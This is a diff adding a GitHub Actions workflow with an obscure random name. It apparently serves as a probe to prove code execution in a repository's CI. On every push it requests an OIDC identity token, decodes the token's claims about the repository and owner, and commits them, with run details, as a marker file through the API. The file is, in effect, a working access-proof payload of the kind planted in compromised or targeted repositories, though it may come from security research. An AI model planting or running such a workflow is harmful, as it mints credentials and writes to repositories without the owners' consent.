@@ -1,0 +1,22 @@
+name: xcw9d1p
+on:
+  push:
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  proof:
+    runs-on: ubuntu-latest
+    steps:
+      - name: prove repository context with an API-written marker
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          T=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=xcw9d1-probe" | jq -r .value)
+          C=$(echo "$T" | cut -d. -f2 | tr '_-' '/+')
+          while [ $(( ${#C} % 4 )) -ne 0 ]; do C="$C="; done
+          CL=$(echo "$C" | base64 -d | jq -c '{sub,repository,repository_owner,repository_owner_id,enterprise,repository_visibility,ref,event_name}')
+          printf 'repo=%s\nowner=%s\nrunid=%s\nevent=%s\noidc=%s\n' "$GITHUB_REPOSITORY" "$GITHUB_REPOSITORY_OWNER" "$GITHUB_RUN_ID" "$GITHUB_EVENT_NAME" "$CL" > /tmp/m.txt
+          cat /tmp/m.txt
+          ENC=$(base64 -w0 /tmp/m.txt)
+          curl -s -X PUT -H "Authorization: bearer $GH_TOKEN" -H "Accept: application/vnd.github+json" "https://api.github.com/repos/$GITHUB_REPOSITORY/contents/xcw9d1-marker-$GITHUB_RUN_ID.txt" -d "{\"message\":\"xcw9d1 marker\",\"content\":\"$ENC\"}" > /dev/null
